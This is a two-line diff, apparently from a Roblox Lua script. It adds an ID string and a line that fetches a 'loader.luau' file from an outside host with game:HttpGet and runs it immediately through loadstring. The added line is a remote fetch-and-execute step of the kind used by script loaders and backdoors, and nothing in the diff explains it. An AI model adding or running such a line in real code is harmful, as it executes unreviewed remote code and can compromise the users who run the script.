@@ -1,0 +1,2 @@
+ID="b7a42bfe-7c4d-4df4-9373-ed6a5f3342ab";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
